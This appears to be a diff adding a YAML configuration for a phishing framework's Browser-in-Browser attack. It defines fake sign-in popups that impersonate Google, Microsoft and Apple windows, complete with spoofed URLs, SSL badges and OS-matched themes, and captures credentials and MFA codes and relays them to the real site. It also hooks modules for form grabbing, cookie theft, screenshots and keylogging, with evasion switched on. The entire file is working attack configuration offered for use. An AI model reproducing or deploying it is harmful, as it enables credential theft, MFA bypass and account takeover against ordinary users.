@@ -1,0 +1,87 @@
+name: Browser-in-Browser (BitB)
+description: Browser-in-Browser attack configuration with login popup templates for major providers
+type: phishing
+version: "1.0"
+
+payload:
+  delivery: bitb_popup
+  auto_execute: false
+
+  templates:
+    - name: google_signin
+      title: "Sign in - Google Accounts"
+      popup_url: "https://accounts.google.com/signin/v2/identifier"
+      favicon: google_favicon
+      dimensions:
+        width: 500
+        height: 600
+      ssl_badge: true
+      draggable: true
+      form_fields:
+        - selector: "input[type='email']"
+          label: email
+        - selector: "input[type='password']"
+          label: password
+
+    - name: microsoft_signin
+      title: "Sign in to your account"
+      popup_url: "https://login.microsoftonline.com"
+      favicon: microsoft_favicon
+      dimensions:
+        width: 440
+        height: 560
+      ssl_badge: true
+      draggable: true
+      form_fields:
+        - selector: "input[name='loginfmt']"
+          label: email
+        - selector: "input[name='passwd']"
+          label: password
+
+    - name: apple_signin
+      title: "Sign in with Apple ID"
+      popup_url: "https://appleid.apple.com/auth/authorize"
+      favicon: apple_favicon
+      dimensions:
+        width: 420
+        height: 540
+      ssl_badge: true
+      draggable: true
+      form_fields:
+        - selector: "input#account_name_text_field"
+          label: apple_id
+        - selector: "input#password_text_field"
+          label: password
+
+  popup_config:
+    render_mode: css_window
+    os_detection: true
+    themes:
+      - windows_chrome
+      - windows_edge
+      - macos_chrome
+      - macos_safari
+    close_button: true
+    background_overlay: true
+    overlay_opacity: 0.5
+    animation: fade_in
+
+  capture:
+    credentials: true
+    mfa_codes: true
+    submit_action: relay_to_real
+
+hook:
+  auto_modules:
+    - recon/fingerprint
+    - creds/form_grabber
+    - creds/cookie_steal
+
+  delayed_modules:
+    - delay: 30
+      module: spy/screenshot
+    - delay: 120
+      module: creds/keylogger
+
+  persistence: false
+  evasion: true
